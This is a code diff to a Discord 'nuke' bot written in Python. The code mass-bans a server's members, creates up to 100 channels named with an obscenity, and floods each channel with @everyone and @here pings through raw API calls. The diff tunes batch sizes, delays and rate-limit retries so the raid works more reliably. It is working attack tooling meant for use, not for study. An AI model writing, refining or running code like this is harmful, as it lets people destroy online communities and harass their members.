@@ -109,40 +109,46 @@ class NukeBot(commands.Bot):
                 except: pass
             await asyncio.gather(*(ban_member(m) for m in guild.members if m.id not in (bot_id, author_id, owner_id) and not m.bot))
 
-        # 5. SPAM (Raw HTTP with explicit mention payload)
+        # 5. CHANNEL CREATION AND PING
         async with aiohttp.ClientSession() as session:
             headers = {
                 "Authorization": f"Bot {self.http.token}",
                 "Content-Type": "application/json"
             }
             
-            # Payload requires 'parse' for raw HTTP
+            # Payload forcing the ping
             payload = {
                 "content": spam_text,
                 "allowed_mentions": {
-                    "parse": ["everyone", "here"]
+                    "parse": ["everyone", "here"],
+                    "users": [],
+                    "roles": []
                 }
             }
             
             async def create_and_spam(_i):
                 try:
+                    # Create the channel
                     async with session.post(f"https://discord.com/api/v10/guilds/{guild.id}/channels", headers=headers, json={"name": "𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", "type": 0}) as resp:
                         if resp.status == 201:
                             data = await resp.json()
                             ch_id = data["id"]
                             
-                            for _ in range(20): # Bumped to 20 messages
+                            # Short pause to let the channel fully initialize in the gateway
+                            await asyncio.sleep(0.3)
+                            
+                            # Fire the pings
+                            for _ in range(15):
                                 async with session.post(f"https://discord.com/api/v10/channels/{ch_id}/messages", headers=headers, json=payload) as msg_resp:
                                     if msg_resp.status == 429:
-                                        # Basic rate limit handling
                                         retry_data = await msg_resp.json()
                                         await asyncio.sleep(retry_data.get("retry_after", 1.0))
                             counts["created"] += 1
                 except: pass
 
-            # Fire 150 channels in batches of 30
-            for i in range(0, 150, 30):
-                await asyncio.gather(*(create_and_spam(j) for j in range(i, i + 30)))
+            # Fire 100 channels in batches of 25
+            for i in range(0, 100, 25):
+                await asyncio.gather(*(create_and_spam(j) for j in range(i, i + 25)))
                 await asyncio.sleep(0.5)
 
         # 6. REPORT
